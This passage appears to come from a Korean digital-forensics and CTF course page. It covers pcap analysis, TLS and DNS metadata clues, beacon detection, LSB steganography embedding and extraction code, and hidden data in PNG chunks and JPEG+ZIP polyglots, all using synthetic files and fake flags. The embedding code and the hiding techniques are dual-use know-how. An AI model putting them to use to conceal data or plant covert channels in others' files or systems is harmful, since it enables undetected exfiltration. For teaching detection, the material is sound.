+    <p>Wireshark GUI에서는 <b>Statistics → Conversations</b>(누가 누구와 얼마나), <b>Follow → TCP Stream</b>, <b>File → Export Objects → HTTP</b>가 같은 기능입니다. 표시 필터(<code>http.request</code>, <code>tcp.stream eq 0</code>, <code>dns.qry.name contains "example"</code>)를 입력해 범위를 좁힙니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>자주 막히는 점</th><th>원인</th><th>대응</th></tr>
+      <tr><td>꺼낸 PNG가 안 열림</td><td>청크 인코딩 줄이 섞였거나, <code>Content-Encoding: gzip</code></td><td>디코딩 후 시그니처 확인</td></tr>
+      <tr><td>본문 길이가 Content-Length보다 짧음</td><td>캡처 중 손실, snaplen 잘림, 연결이 끊김</td><td>caplen/원래 길이와 누락 구간 확인</td></tr>
+      <tr><td>한 스트림에 응답이 여러 개</td><td>HTTP keep-alive로 한 연결에 여러 요청</td><td>응답 경계를 길이로 나눠 하나씩 추출</td></tr>
+      <tr><td>체크섬 오류가 잔뜩 표시됨</td><td>송신 쪽 캡처에서 NIC가 체크섬을 나중에 계산(오프로드)</td><td>대부분 정상. 도구의 체크섬 검증 옵션을 끄고 판단</td></tr>
+      <tr><td>시간이 어긋남</td><td>캡처 장비의 시계 오차, 시간대</td><td>알려진 이벤트(NTP, 로그 시각)로 보정</td></tr>
+    </table></div>
+
+    <h3 id="network-tls"><span class="num">7-4</span>암호화 트래픽과 DNS 단서</h3>
+    <p>요즘 대부분의 웹 트래픽은 TLS(HTTPS)로 암호화되어 있어서 본문은 읽을 수 없습니다. 그래도 남는 것이 많습니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>남는 단서</th><th>설명</th></tr>
+      <tr><td>IP·포트·시각·바이트 수</td><td>누구와 언제 얼마나 통신했는지(메타데이터). 비콘 주기 분석에 충분</td></tr>
+      <tr><td>DNS 질의</td><td>접속 전에 이름을 물어봄. 평문 DNS면 어느 도메인을 찾았는지 그대로 보임(DoH/DoT면 숨음)</td></tr>
+      <tr><td>SNI(서버 이름 표시)</td><td>TLS ClientHello의 확장에 서버 이름이 <b>평문</b>으로 들어 있음(ECH를 쓰면 숨음). 위 합성 캡처에서도 <code>club.example.org</code>가 읽힘</td></tr>
+      <tr><td>인증서(TLS 1.2까지)</td><td>서버 인증서 발급자·유효 기간이 평문. TLS 1.3은 암호화됨</td></tr>
+      <tr><td>지문(JA3/JA4)</td><td>ClientHello의 암호 모음·확장 순서를 해시한 값. 같은 클라이언트 프로그램을 식별</td></tr>
+    </table></div>
+    <p><b>복호화</b>가 가능한 경우는 한정적입니다. 내가 제어하는 클라이언트에서 브라우저의 <code>SSLKEYLOGFILE</code>에 세션 키를 남기고 그 파일을 Wireshark에 넣으면 해당 캡처를 풀 수 있습니다. 서버의 개인 키만으로는 키 교환에 ECDHE를 쓰는 현대 설정의 트래픽을 풀 수 없습니다. 어느 쪽이든 허가받은 환경에서만 합니다.</p>
+    <p>위 합성 캡처의 마지막 DNS 질의 <code>mfrggzdf…m4d.t.example.net</code>도 눈여겨볼 만합니다. 이름 앞의 <b>길고 의미 없어 보이는 라벨</b>이 <b>DNS 터널링</b>의 전형적인 모양입니다. DNS 라벨은 최대 63자, 전체 이름은 253자까지라 데이터를 base32 같은 글자 집합으로 바꿔 질의 이름에 실어 보내는 방법이 있습니다. (질의에 TXT 레코드를 쓰는 점도 특징입니다.) 이 이름은 base32 모양으로 직접 지어낸 합성 문자열이라 디코딩해도 의미 있는 내용은 나오지 않으니, 여기서는 모양(긴 라벨, TXT 질의)만 단서로 삼습니다. 다음은 이와 별개로 접속 시각의 규칙성(<b>비콘</b>)을 계산하는 작은 분석입니다.</p>
+<pre class="code"><span class="k">import</span> random
+<span class="k">import</span> statistics
+
+rnd = random.Random(<span class="num">11</span>)
+<span class="c"># 합성 연결 시작 시각(초): 하나는 60초마다 ±3초 흔들리며 접속(자동 프로그램), 하나는 사람이 브라우징</span>
+beacon = [i * <span class="num">60</span> + rnd.uniform(-<span class="num">3</span>, <span class="num">3</span>) <span class="k">for</span> i <span class="k">in</span> <span class="p">range</span>(<span class="num">30</span>)]
+human = <span class="p">sorted</span>(rnd.uniform(<span class="num">0</span>, <span class="num">1800</span>) <span class="k">for</span> _ <span class="k">in</span> <span class="p">range</span>(<span class="num">30</span>))
+
+
+<span class="k">def</span> summarize(name, times):
+    gaps = [b - a <span class="k">for</span> a, b <span class="k">in</span> <span class="p">zip</span>(times, times[<span class="num">1</span>:])]
+    mean, sd = statistics.mean(gaps), statistics.stdev(gaps)
+    cv = sd / mean                                   <span class="c"># 변동 계수: 작을수록 규칙적</span>
+    verdict = <span class="s">"주기적(비콘 의심)"</span> <span class="k">if</span> cv &lt; <span class="num">0.2</span> <span class="k">else</span> <span class="s">"불규칙"</span>
+    <span class="p">print</span>(<span class="s">f"{name:7s} 평균 간격 {mean:6.1f}초  표준편차 {sd:5.1f}  변동계수 {cv:4.2f} -&gt; {verdict}"</span>)
+
+
+summarize(<span class="s">"자동 접속"</span>, beacon)
+summarize(<span class="s">"사람 접속"</span>, human)</pre>
+<pre class="output" data-run="false">자동 접속   평균 간격   60.1초  표준편차   2.4  변동계수 0.04 -&gt; 주기적(비콘 의심)
+사람 접속   평균 간격   61.9초  표준편차  60.1  변동계수 0.97 -&gt; 불규칙</pre>
+    <p>자동화된 프로그램은 일정한 주기(여기서는 60초 ±3초)로 접속하므로 <b>변동 계수(표준편차/평균)</b>가 매우 작습니다. 사람의 브라우징은 간격이 들쭉날쭉합니다. 이 방법만으로 악성이라고 결론 내지는 못하고(업데이트 확인, 시계 동기화도 주기적입니다), 목적지·바이트 수·프로세스(6장의 netscan)와 함께 판단합니다.</p>
+    <p><b>자주 하는 실수</b></p>
+    <ul>
+      <li>pcap의 시각을 곧바로 KST로 읽는다 → 파일은 UTC이고, 도구가 표시할 때 로컬로 바꿉니다.</li>
+      <li>Follow Stream 화면의 글자만 복사해 파일로 만든다 → 바이너리가 깨집니다. "Raw"로 저장하거나 Export Objects를 씁니다.</li>
+      <li>스트림 방향을 섞는다 → 요청(클라이언트→서버)과 응답(서버→클라이언트)은 서로 다른 방향 흐름입니다.</li>
+      <li>암호화된 연결을 "내용이 없다"고 본다 → 메타데이터(IP, SNI, 시각, 양)로도 가설을 세울 수 있습니다.</li>
+      <li>캡처 파일의 해시를 기록하지 않는다 → 분석 도중 저장하며 바뀌는 일이 생깁니다. 원본 pcap은 읽기 전용으로 두고 사본으로 작업합니다.</li>
+    </ul>
+    <p><a href="/study/ctf?category=FORENSICS">관련 CTF 포렌식 문제에서 가상 자료 분석하기</a></p>
+
+    <div class="quiz">
+      <h4>✅ 확인 문제</h4>
+      <details><summary>Q1. 파일의 처음 4바이트가 <code>D4 C3 B2 A1</code>입니다. 어떤 형식이고 무엇을 알 수 있나요?</summary><span class="ans">리틀 엔디언·마이크로초 정밀도의 pcap</span> — 같은 pcap의 빅 엔디언은 <code>A1 B2 C3 D4</code>이고, pcapng는 <code>0A 0D 0D 0A</code>로 시작합니다.</details>
+      <details><summary>Q2. 같은 seq의 세그먼트가 두 번 보입니다. 재조립할 때 어떻게 하나요?</summary><span class="ans">재전송으로 보고 같은 위치에 한 번만 반영한다</span> — 내용이 서로 다르면 중첩 세그먼트이므로 따로 기록하고 도구의 처리 정책을 확인합니다.</details>
+      <details><summary>Q3. HTTPS 트래픽에서 본문을 읽을 수 없는데도 접속한 사이트 이름을 알 수 있는 이유는?</summary><span class="ans">DNS 질의와 TLS ClientHello의 SNI가 평문이기 때문</span> — DoH/DoT나 ECH를 쓰면 이 단서도 숨겨집니다.</details>
+      <details><summary>Q4. 일정한 주기(예: 60초)로 같은 목적지에 접속하는 호스트가 있습니다. 바로 악성이라고 판정해도 될까요?</summary><span class="ans">아니오, 의심 단서일 뿐이다</span> — 소프트웨어 업데이트나 시계 동기화도 주기적입니다. 목적지, 전송량, 프로세스와 함께 판단합니다.</details>
+    </div>
+    <div class="tip"><b>🧩 7장 미니 과제</b>① 본인 PC에서 <code>tcpdump -i 인터페이스 -w my.pcap -c 200</code>(관리자 권한)으로 200개 패킷을 캡처해 <code>tcpdump -nn -r my.pcap</code>으로 읽고 DNS 질의를 모두 적어 보세요. 개인 계정 정보가 들어갈 수 있으니 사본은 만들지 말고 분석 후 삭제합니다. ② 위 코드의 재조립 부분에서 <code>segs</code>의 한 조각(<code>seq=5058</code>)을 일부러 빼고 실행해 <code>!!</code> 누락 경고와 본문 길이 불일치가 나오는지 확인하세요. ③ <a href="/study/ctf?category=FORENSICS">FORENSICS 분야의 CTF 문제</a> 중 pcap 첨부 문제를 풀고, Follow Stream과 Export Objects 중 어느 쪽이 더 편했는지 기록합니다.</div>
+    <label class="done-check"><input type="checkbox" data-done="network"> 7장 완료</label>
+  </section>
+  <section class="part" id="stego" data-part="stego">
+    <h2>8. 스테가노그래피</h2>
+    <p class="lead">암호화는 "내용을 못 읽게" 하지만 숨긴 사실 자체는 드러냅니다. <b>스테가노그래피(steganography)</b>는 정상으로 보이는 파일 안에 "무언가 있다는 사실"까지 감추는 기술입니다. 포렌식에서는 그 틈을 찾아내고 꺼내는 일이 됩니다.</p>
+    <p>이미지, 오디오, 텍스트 안에 데이터를 숨기는 방법은 셀 수 없이 많지만, 입문 CTF와 실제 사고에서 자주 나오는 것은 대체로 몇 가지로 정리됩니다. 이 장은 <b>분류 → LSB → 청크·꼬리 데이터·메타데이터 → 텍스트 속 보이지 않는 글자 → 검출·추출 순서</b>로 갑니다. 실습 파일은 모두 직접 만든 합성 자료이고, 숨겨진 메시지는 CTF 형식의 가짜 값입니다. 이 장의 지식은 <b>숨은 데이터를 찾고 막는 방어와 CTF</b>에 씁니다. 남의 서비스에 비밀 통로를 심는 데 쓰지 않습니다.</p>
+
+    <h3 id="stego-concept"><span class="num">8-1</span>숨기는 위치 분류</h3>
+    <p>숨기는 방법은 크게 "파일 구조의 빈틈", "내용(픽셀·샘플)의 아주 작은 변경", "사람 눈에 안 보이는 글자"로 나눌 수 있습니다. 분류를 알면 도구를 고르는 일이 빨라집니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>분류</th><th>방법</th><th>단서</th><th>1차 도구</th></tr>
+      <tr><td rowspan="3">파일 구조의 빈틈</td><td>끝 표시 뒤에 데이터 덧붙임(JPEG <code>FF D9</code>, PNG <code>IEND</code> 뒤)</td><td>파일 크기가 그림에 비해 큼, 뷰어는 정상</td><td><code>xxd</code>, <code>binwalk</code>, <code>exiftool</code> 경고</td></tr>
+      <tr><td>메타데이터·보조 청크(EXIF 주석, PNG tEXt, 비공개 청크)</td><td>비정상적으로 긴 문자열, 낯선 청크 이름</td><td><code>exiftool</code>, <code>strings</code>, 청크 파서</td></tr>
+      <tr><td>컨테이너 겹치기(JPEG+ZIP 폴리글롯, 파일 속 파일)</td><td>시그니처가 두 번 이상 나옴</td><td><code>binwalk -e</code>, <code>unzip -l</code></td></tr>
+      <tr><td rowspan="3">내용 속 변경</td><td>LSB(최하위 비트)에 비트 삽입(PNG·BMP·WAV)</td><td>육안으로 구분 불가, 비트 평면에 무늬</td><td><code>zsteg</code>, StegSolve, 직접 코드</td></tr>
+      <tr><td>변환 영역(JPEG의 DCT 계수 등)에 삽입</td><td>통계적 이상, 암호 요구</td><td><code>steghide</code>, <code>stegseek</code>, <code>outguess</code></td></tr>
+      <tr><td>오디오의 스펙트로그램·위상, 영상 프레임 속 그림</td><td>스펙트로그램에 글자·QR이 보임</td><td>Audacity, Sonic Visualiser</td></tr>
+      <tr><td rowspan="2">텍스트</td><td>제로폭 문자(U+200B 등), 줄 끝 공백·탭</td><td>글자 수와 바이트 수 불일치</td><td><code>xxd</code>, <code>cat -A</code>, 유니코드 검사</td></tr>
+      <tr><td>대소문자·동형 글자(homoglyph), 단어 선택</td><td>어색한 철자·간격</td><td>눈과 스크립트</td></tr>
+    </table></div>
+    <p>스테가노그래피를 평가하는 세 가지 기준이 있습니다. <b>비가시성</b>(눈·귀로 모름), <b>용량</b>(얼마나 숨기는가), <b>강건성</b>(압축·크기 변경·화면 캡처를 견디는가)입니다. 셋을 동시에 만족하기 어려워서 방법마다 약점이 있고, 그 약점이 곧 검출 방법입니다. 예를 들어 LSB는 용량이 크고 눈에 안 보이지만 <b>JPEG로 다시 저장하면 사라집니다</b>.</p>
+    <div class="note"><b>워터마크와 다릅니다</b>저작권 표시용 워터마크는 지우기 어렵게(강건하게) 넣는 것이 목적이고, 스테가노그래피는 존재 자체를 숨기는 것이 목적입니다. 둘 다 "작은 변경"이라는 기술을 공유하지만 목표가 다릅니다.</div>
+
+    <h3 id="stego-lsb"><span class="num">8-2</span>LSB 삽입과 추출</h3>
+    <p>컬러 이미지의 한 픽셀 값(0~255)에서 가장 낮은 비트(LSB, Least Significant Bit)는 값을 1만 바꿉니다. 예를 들어 R=200(<code>11001000</code>)을 201(<code>11001001</code>)로 바꿔도 눈으로는 알 수 없습니다. 이 최하위 비트들에 메시지의 비트를 한 개씩 줄 세우면, 픽셀 N개로 N비트를 숨길 수 있습니다.</p>
+    <p>아래 코드는 라이브러리 없이 <b>PNG를 직접 쓰고 읽으며</b> 64×24 이미지의 R 채널 LSB에 메시지를 넣고 꺼냅니다. 맨 앞 2바이트에 길이를 먼저 적는 간단한 규칙을 썼습니다. 이미지는 일부러 규칙적으로 만들어 두어서 표지(cover) 이미지의 LSB가 전부 0입니다.</p>
+<pre class="code"><span class="k">import</span> struct
+<span class="k">import</span> zlib
+
+W, H = <span class="num">64</span>, <span class="num">24</span>
+
+
+<span class="k">def</span> chunk(kind, body):
+    <span class="k">return</span> struct.pack(<span class="s">"&gt;I"</span>, <span class="p">len</span>(body)) + kind + body + struct.pack(<span class="s">"&gt;I"</span>, zlib.crc32(kind + body))
+
+
+<span class="k">def</span> write_png(pix):                                  <span class="c"># RGB 8비트, 필터 0</span>
+    rows = <span class="s">b""</span>.join(<span class="s">b"\x00"</span> + <span class="p">bytes</span>(pix[y * W * <span class="num">3</span>:(y + <span class="num">1</span>) * W * <span class="num">3</span>]) <span class="k">for</span> y <span class="k">in</span> <span class="p">range</span>(H))
+    <span class="k">return</span> (<span class="s">b"\x89PNG\r\n\x1a\n"</span> + chunk(<span class="s">b"IHDR"</span>, struct.pack(<span class="s">"&gt;IIBBBBB"</span>, W, H, <span class="num">8</span>, <span class="num">2</span>, <span class="num">0</span>, <span class="num">0</span>, <span class="num">0</span>))
+            + chunk(<span class="s">b"IDAT"</span>, zlib.compress(rows, <span class="num">9</span>)) + chunk(<span class="s">b"IEND"</span>, <span class="s">b""</span>))
+
+
+<span class="k">def</span> read_png(data):                                  <span class="c"># 위에서 쓴 단순한 PNG(필터 0)만 읽는다</span>
+    pos, idat = <span class="num">8</span>, <span class="s">b""</span>
+    <span class="k">while</span> pos &lt; <span class="p">len</span>(data):
+        n, kind = struct.unpack_from(<span class="s">"&gt;I4s"</span>, data, pos)
+        <span class="k">if</span> kind == <span class="s">b"IDAT"</span>:
+            idat += data[pos + <span class="num">8</span>:pos + <span class="num">8</span> + n]
+        pos += <span class="num">12</span> + n
+    raw = zlib.decompress(idat)
+    <span class="k">return</span> <span class="p">bytearray</span>(<span class="s">b""</span>.join(raw[y * (W * <span class="num">3</span> + <span class="num">1</span>) + <span class="num">1</span>:(y + <span class="num">1</span>) * (W * <span class="num">3</span> + <span class="num">1</span>)] <span class="k">for</span> y <span class="k">in</span> <span class="p">range</span>(H)))
+
+
+<span class="c"># 규칙적인 "표지 그림": R=4의 배수, G=짝수, B=체크무늬 -&gt; LSB가 일정한 무늬를 가진다</span>
+cover = <span class="p">bytearray</span>()
+<span class="k">for</span> y <span class="k">in</span> <span class="p">range</span>(H):
+    <span class="k">for</span> x <span class="k">in</span> <span class="p">range</span>(W):
+        cover += <span class="p">bytes</span>([x * <span class="num">4</span> % <span class="num">256</span>, y * <span class="num">10</span> % <span class="num">256</span>, (x + y) * <span class="num">3</span> % <span class="num">256</span>])
+
+
+<span class="k">def</span> embed(pix, message, channel=<span class="num">0</span>):
+    data = struct.pack(<span class="s">"&gt;H"</span>, <span class="p">len</span>(message)) + message                      <span class="c"># 길이 2바이트 + 본문</span>
+    bits = [(byte &gt;&gt; (<span class="num">7</span> - i)) &amp; <span class="num">1</span> <span class="k">for</span> byte <span class="k">in</span> data <span class="k">for</span> i <span class="k">in</span> <span class="p">range</span>(<span class="num">8</span>)]
+    <span class="k">assert</span> <span class="p">len</span>(bits) &lt;= W * H, <span class="s">"용량 초과"</span>
+    out = <span class="p">bytearray</span>(pix)
+    <span class="k">for</span> i, bit <span class="k">in</span> <span class="p">enumerate</span>(bits):
+        out[i * <span class="num">3</span> + channel] = (out[i * <span class="num">3</span> + channel] &amp; <span class="num">0xFE</span>) | bit          <span class="c"># 최하위 비트(LSB)만 바꾼다</span>
+    <span class="k">return</span> out
+
+
+<span class="k">def</span> extract(pix, channel=<span class="num">0</span>):
+    bits = [pix[i * <span class="num">3</span> + channel] &amp; <span class="num">1</span> <span class="k">for</span> i <span class="k">in</span> <span class="p">range</span>(W * H)]
+    to_bytes = <span class="k">lambda</span> b: <span class="p">bytes</span>(<span class="p">int</span>(<span class="s">""</span>.join(<span class="p">map</span>(<span class="p">str</span>, b[i:i + <span class="num">8</span>])), <span class="num">2</span>) <span class="k">for</span> i <span class="k">in</span> <span class="p">range</span>(<span class="num">0</span>, <span class="p">len</span>(b) - <span class="num">7</span>, <span class="num">8</span>))
+    size = struct.unpack(<span class="s">"&gt;H"</span>, to_bytes(bits[:<span class="num">16</span>]))[<span class="num">0</span>]
+    <span class="k">return</span> to_bytes(bits[<span class="num">16</span>:<span class="num">16</span> + size * <span class="num">8</span>])
+
+
+secret = <span class="s">b"COMS{lsb_is_quiet_not_invisible}"</span>
+stego = embed(cover, secret)
+png = write_png(stego)
+<span class="p">print</span>(<span class="s">"PNG 크기:"</span>, <span class="p">len</span>(png), <span class="s">"바이트 / 용량:"</span>, W * H // <span class="num">8</span>, <span class="s">"바이트 중"</span>, <span class="p">len</span>(secret) + <span class="num">2</span>, <span class="s">"바이트 사용"</span>)
+<span class="p">print</span>(<span class="s">"표지와 가장 크게 다른 값:"</span>, <span class="p">max</span>(<span class="p">abs</span>(a - b) <span class="k">for</span> a, b <span class="k">in</span> <span class="p">zip</span>(cover, stego)))
+<span class="p">print</span>(<span class="s">"PNG에서 읽은 R 채널:"</span>, extract(read_png(png), <span class="num">0</span>))
+<span class="p">print</span>(<span class="s">"B 채널로 읽으면:"</span>, extract(read_png(png), <span class="num">2</span>)[:<span class="num">12</span>])
+
+<span class="p">print</span>(<span class="s">"\nR 채널 LSB 평면(처음 5줄, #=1):"</span>)
+<span class="k">for</span> y <span class="k">in</span> <span class="p">range</span>(<span class="num">5</span>):
+    <span class="p">print</span>(<span class="s">""</span>.join(<span class="s">"#"</span> <span class="k">if</span> stego[(y * W + x) * <span class="num">3</span>] &amp; <span class="num">1</span> <span class="k">else</span> <span class="s">"."</span> <span class="k">for</span> x <span class="k">in</span> <span class="p">range</span>(W)))
+<span class="p">print</span>(<span class="s">"표지의 R 채널 LSB는 전부 0이므로 위의 #들이 곧 메시지 비트다."</span>)</pre>
+<pre class="output" data-run="false">PNG 크기: 4155 바이트 / 용량: 192 바이트 중 34 바이트 사용
+표지와 가장 크게 다른 값: 1
+PNG에서 읽은 R 채널: b'COMS{lsb_is_quiet_not_invisible}'
+B 채널로 읽으면: b'UUUUUU\xaa\xaa\xaa\xaa\xaa\xaa'
+
+R 채널 LSB 평면(처음 5줄, #=1):
+..........#......#....##.#..####.#..##.#.#.#..##.####.##.##.##..
+.###..##.##...#..#.#####.##.#..#.###..##.#.#####.###...#.###.#.#
+.##.#..#.##..#.#.###.#...#.#####.##.###..##.####.###.#...#.#####
+.##.#..#.##.###..###.##..##.#..#.###..##.##.#..#.##...#..##.##..
+.##..#.#.#####.#................................................
+표지의 R 채널 LSB는 전부 0이므로 위의 #들이 곧 메시지 비트다.</pre>
+    <p>출력에서 읽을 점들입니다.</p>
+    <ul>
+      <li><b>표지와 가장 크게 다른 값이 1</b>입니다. 사람이 구분할 수 없는 변화이고, 이것이 LSB의 장점입니다.</li>
+      <li>같은 PNG를 <b>R 채널</b>로 읽으면 메시지가 나오지만 <b>B 채널</b>로 읽으면 <code>UUUU</code>(<code>0x55</code>, 체크무늬) 같은 쓸모없는 값이 나옵니다. 어느 채널·어느 비트·어떤 순서(행 우선/열 우선)·몇 비트로 넣었는지가 정답을 갈라서, 도구는 이 조합을 모두 시험합니다.</li>
+      <li>LSB 평면을 글자로 찍은 그림에서 <b>앞쪽 약 4줄만 무늬가 뒤죽박죽</b>이고 나머지는 모두 <code>.</code>입니다. 메시지가 들어간 구간이 눈에 띕니다. 표지 이미지가 규칙적이라 더 쉽게 보이는 것이고, 실제 사진은 LSB에도 잡음이 있어서 표지와 비교할 원본 없이는 통계적 검정(카이제곱, RS 분석)을 씁니다.</li>
+    </ul>
+    <div class="warn"><b>LSB는 손실 압축에 약합니다</b>JPEG로 다시 저장하거나 크기를 줄이거나 화면 캡처를 하면 픽셀 값이 바뀌어 LSB의 내용이 사라집니다. 그래서 LSB는 <b>PNG, BMP, WAV</b>처럼 손실이 없는 형식에 씁니다. JPEG에 숨기는 도구(<code>steghide</code>, <code>OutGuess</code>)는 픽셀이 아니라 <b>압축된 DCT 계수</b>의 LSB를 바꿉니다.</div>
+    <p>CTF에서 LSB를 만났을 때의 순서입니다.</p>
+    <ol>
+      <li><b>zsteg</b>로 PNG/BMP를 일괄 시험합니다: <code>zsteg -a image.png</code> (채널·비트·순서 조합을 모두 시도합니다).</li>
+      <li>StegSolve나 Aperi'Solve로 <b>비트 평면</b>(R/G/B/알파, 0~7번 비트)을 하나씩 보면서 이상한 무늬나 글자를 찾습니다.</li>
+      <li>무늬가 보이면 그 채널·비트에서 바이트를 추출하는 코드를 직접 씁니다(위와 같은 방식). 순서가 <code>MSB 우선/LSB 우선</code>인지, <code>행 우선/열 우선</code>인지 바꿔 봅니다.</li>
+      <li>추출된 데이터의 앞 바이트가 시그니처(2장)인지 봅니다. 그 안에 PNG·ZIP·텍스트가 또 들어 있을 수 있습니다.</li>
+    </ol>
+
+    <h3 id="stego-chunk"><span class="num">8-3</span>청크, 꼬리 데이터, 메타데이터</h3>
+    <p>PNG는 <b>청크(chunk)</b>를 이어 붙인 구조입니다. 청크 하나는 <code>[길이 4바이트][이름 4글자][데이터][CRC32 4바이트]</code>이고, 필수 청크는 <code>IHDR → (PLTE) → IDAT … → IEND</code>입니다. 청크 이름의 대소문자에는 규칙이 있습니다. 첫 글자가 소문자면 <b>보조(ancillary)</b> 청크라서 뷰어가 몰라도 무시하고 그림은 정상으로 보입니다. 이 성질 때문에 보조 청크는 숨기기 좋은 틈이 됩니다. 아래는 합성 PNG를 만들고 청크를 하나씩 읽어 CRC를 검증하는 코드입니다. 파일에는 설명(<code>tEXt</code>), 이름이 표준에 없는 비공개 청크(<code>stEg</code>), <code>IEND</code> 뒤의 꼬리 문자열이 들어 있습니다.</p>
+<pre class="code"><span class="k">import</span> struct
+<span class="k">import</span> zlib
+
+
+<span class="k">def</span> chunk(kind, body):
+    <span class="k">return</span> struct.pack(<span class="s">"&gt;I"</span>, <span class="p">len</span>(body)) + kind + body + struct.pack(<span class="s">"&gt;I"</span>, zlib.crc32(kind + body))
+
+
+<span class="c"># 합성 PNG: 1x1 그림 + 설명(tEXt) + 비공개 보조 청크(stEg) + IEND 뒤에 붙인 꼬리 데이터</span>
+png = (<span class="s">b"\x89PNG\r\n\x1a\n"</span>
+       + chunk(<span class="s">b"IHDR"</span>, struct.pack(<span class="s">"&gt;IIBBBBB"</span>, <span class="num">1</span>, <span class="num">1</span>, <span class="num">8</span>, <span class="num">2</span>, <span class="num">0</span>, <span class="num">0</span>, <span class="num">0</span>))
+       + chunk(<span class="s">b"tEXt"</span>, <span class="s">b"Comment\x00club photo, retouched"</span>)
+       + chunk(<span class="s">b"stEg"</span>, <span class="s">b"COMS{chunks_can_hold_anything}"</span>)
+       + chunk(<span class="s">b"IDAT"</span>, zlib.compress(<span class="s">b"\x00\x20\x80\xd0"</span>))
+       + chunk(<span class="s">b"IEND"</span>, <span class="s">b""</span>)
+       + <span class="s">b"\nTRAILER: second half of the note is after the end marker\n"</span>)
+
+<span class="c"># === 분석 ===</span>
+STANDARD = {<span class="s">b"IHDR"</span>, <span class="s">b"PLTE"</span>, <span class="s">b"IDAT"</span>, <span class="s">b"IEND"</span>, <span class="s">b"tEXt"</span>, <span class="s">b"zTXt"</span>, <span class="s">b"iTXt"</span>, <span class="s">b"pHYs"</span>, <span class="s">b"gAMA"</span>, <span class="s">b"sRGB"</span>, <span class="s">b"cHRM"</span>,
+            <span class="s">b"tIME"</span>, <span class="s">b"bKGD"</span>, <span class="s">b"sBIT"</span>, <span class="s">b"iCCP"</span>, <span class="s">b"eXIf"</span>, <span class="s">b"tRNS"</span>, <span class="s">b"sPLT"</span>, <span class="s">b"hIST"</span>}
+pos, end = <span class="num">8</span>, <span class="k">None</span>
+<span class="k">assert</span> png[:<span class="num">8</span>] == <span class="s">b"\x89PNG\r\n\x1a\n"</span>, <span class="s">"PNG 시그니처가 아님"</span>
+<span class="p">print</span>(<span class="s">"오프셋  길이  이름   CRC"</span>)
+<span class="k">while</span> pos &lt; <span class="p">len</span>(png):
+    size, kind = struct.unpack_from(<span class="s">"&gt;I4s"</span>, png, pos)
+    body = png[pos + <span class="num">8</span>:pos + <span class="num">8</span> + size]
+    crc_ok = struct.unpack_from(<span class="s">"&gt;I"</span>, png, pos + <span class="num">8</span> + size)[<span class="num">0</span>] == zlib.crc32(kind + body)
+    notes = []
+    <span class="k">if</span> kind <span class="k">not</span> <span class="k">in</span> STANDARD:
+        notes.append(<span class="s">"표준에 없는 청크"</span>)
+    <span class="k">if</span> kind[<span class="num">0</span>:<span class="num">1</span>].islower():
+        notes.append(<span class="s">"보조(ancillary) 청크: 뷰어가 무시해도 그림은 정상"</span>)
+    <span class="k">if</span> kind <span class="k">in</span> (<span class="s">b"tEXt"</span>, <span class="s">b"stEg"</span>):
+        notes.append(body.replace(<span class="s">b"\x00"</span>, <span class="s">b" = "</span>).decode(<span class="s">"latin-1"</span>))
+    <span class="p">print</span>(<span class="s">f"{pos:5d} {size:5d}  {kind.decode()}  {'OK' if crc_ok else 'CRC 불일치':8s} {' | '.join(notes)}"</span>)
+    pos += <span class="num">12</span> + size
+    <span class="k">if</span> kind == <span class="s">b"IEND"</span>:
+        end = pos
+        <span class="k">break</span>
+<span class="p">print</span>(<span class="s">f"\nIEND 뒤에 남은 바이트: {len(png) - end}  -&gt;"</span>, png[end:])</pre>
+<pre class="output" data-run="false">오프셋  길이  이름   CRC
+    8    13  IHDR  OK       
+   33    29  tEXt  OK       보조(ancillary) 청크: 뷰어가 무시해도 그림은 정상 | Comment = club photo, retouched
+   74    30  stEg  OK       표준에 없는 청크 | 보조(ancillary) 청크: 뷰어가 무시해도 그림은 정상 | COMS{chunks_can_hold_anything}
+  116    12  IDAT  OK       
+  140     0  IEND  OK       
+
+IEND 뒤에 남은 바이트: 58  -&gt; b'\nTRAILER: second half of the note is after the end marker\n'</pre>
+    <p>도구가 같은 파일을 어떻게 보여 주는지 봅니다. 코드로 만든 파일을 같은 이름(<code>hidden.png</code>)으로 저장한 것입니다.</p>
+<pre class="code" data-run="false">$ file hidden.png
+$ exiftool -s -Comment -Warning hidden.png
+$ strings -n 8 hidden.png | tail -n 3
+$ xxd -s -64 hidden.png</pre>
+<pre class="output" data-run="false">hidden.png: PNG image data, 1 x 1, 8-bit/color RGB, non-interlaced
+Comment                         : club photo, retouched
+Warning                         : [minor] Trailer data after PNG IEND chunk
+club photo, retouched
+stEgCOMS{chunks_can_hold_anything}%w
+TRAILER: second half of the note is after the end marker
+00000092: 4e44 ae42 6082 0a54 5241 494c 4552 3a20  ND.B`..TRAILER: 
+000000a2: 7365 636f 6e64 2068 616c 6620 6f66 2074  second half of t
+000000b2: 6865 206e 6f74 6520 6973 2061 6674 6572  he note is after
+000000c2: 2074 6865 2065 6e64 206d 6172 6b65 720a   the end marker.</pre>
+    <p><code>exiftool</code>은 <code>Comment</code>와 함께 <code>Trailer data after PNG IEND chunk</code> 경고로 꼬리 데이터의 존재를 알려 줍니다. <code>strings</code>는 비공개 청크 내용과 꼬리 문자열을 평문으로 건져 올립니다. 마지막 <code>xxd -s -64</code>는 파일 끝 64바이트를 직접 보여 줍니다. <code>49 45 4e 44 ae 42 60 82</code>(IEND와 CRC) 바로 뒤의 <code>0a 54 52 41 49 4c 45 52</code>가 꼬리 데이터의 시작입니다. 뷰어는 IEND에서 읽기를 멈추므로 이 구간은 그림에 아무 영향을 주지 않습니다.</p>
+    <p>JPEG도 마찬가지입니다. 끝 마커 <code>FF D9</code> 뒤에 다른 파일을 이어 붙여도 뷰어는 정상으로 열고, 반대로 <code>unzip</code> 같은 도구는 <b>파일 끝에서부터</b> 구조를 찾기 때문에 앞에 JPEG가 붙어 있어도 ZIP으로 열어 줍니다. 아래는 사진(<code>photo.jpg</code>) 뒤에 ZIP을 붙인 합성 파일 <code>holiday.jpg</code>입니다.</p>
+<pre class="code" data-run="false">$ unzip -l holiday.jpg
+$ unzip -p holiday.jpg note.txt
+$ xxd -s 1255 -l 16 holiday.jpg</pre>
+<pre class="output" data-run="false">Archive:  holiday.jpg
+warning [holiday.jpg]:  1261 extra bytes at beginning or within zipfile
+  (attempting to process anyway)
+  Length      Date    Time    Name
+---------  ---------- -----   ----
+       29  03-14-2026 10:20   note.txt
+---------                     -------
+       29                     1 file
+warning [holiday.jpg]:  1261 extra bytes at beginning or within zipfile
+  (attempting to process anyway)
+COMS{zip_after_the_jpeg_end}
